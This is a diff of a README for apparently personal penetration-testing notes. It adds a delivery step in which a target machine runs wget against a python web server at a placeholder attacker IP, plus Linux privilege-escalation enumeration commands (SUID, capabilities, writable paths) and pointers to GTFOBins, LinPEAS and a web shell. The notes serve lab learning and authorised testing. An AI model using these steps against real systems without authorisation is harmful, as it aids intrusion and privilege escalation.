@@ -6,7 +6,7 @@ This repository shall collect a various collection of commands and other useful 
 Here will be some links to either external or files inside this Repo that have been useful in the past.
 - Useful Wordlists and other Payloads: [PayloadsAllTheThings](https://github.com/swisskyrepo/PayloadsAllTheThings/)
 - [ReverseShellGenerator](https://www.revshells.com/)
-
+- Executables that can be used to bypass local security restrictions: [GTFOBins](https://gtfobins.org/)
 # Reconnaissance
 ## Portscans
 First step is *always* to do proper reconnaisance.  
@@ -63,11 +63,51 @@ Usage:
 # Weaponization
 ## Web-Shells
 When Execution of payload is possible inside the WebApp, a Web-Shell might be the next step.  
-An exmaple file can be found [here](./Payloads/php-web-shell.php) (needs to be edited).
+An example file can be found [here](./Payloads/php-web-shell.php) (needs to be edited).
 
 # Delivery
+## Local Python Web-Server
+During the test, when already access has been established to the target and files need to be exchanged, I highly recommend using the local python WebServer.  
+The target can then access the local directory of the attacker machine and download files.
+
+```bash
+# Attacker Machine
+sudo python3 -m http.server 8080
+
+# Target machine
+wget http://<attackerIP>:8080/<desiredFilename>
+```
+
 # Exploitation
 ## Privilege Escalation
+### Linux
+#### LinPEAS
+LinPEAS does a lot of the things, that are described in the chapter "Linux" but fully automated.  
+Inside the THM Attack Box the LinPEAS Script is already downloaded (/root/Desktop/Tools/PEAS/linPEAS) and can be copied to the target machine (refer to [Delivery](#delivery) chapter).  
+Before execution, make sure to adjust the terminal settings (Edit -> Profile Preferences... -> Scrolling -> tick the "Unlimited" box).
+
+
+#### sbit
+Search for executables that have the sbit set, so higher privileges can be achieved during execution.
+
+```bash
+find / -type f -perm -04000 -ls 2>/dev/null
+```
+Compare the executables found with [this](https://gtfobins.org/) website.
+
+#### capabilities
+Same as sbit, just with capabilities.
+
+```bash
+getcap -r / 2>/dev/null
+```
+
+#### Writable Locations
+```bash
+find / -writable 2>/dev/null | cut -d "/" -f 2,3 | grep -v proc | sort -u
+```
+
+### Windows
 
 # Installation
 # Command & Control
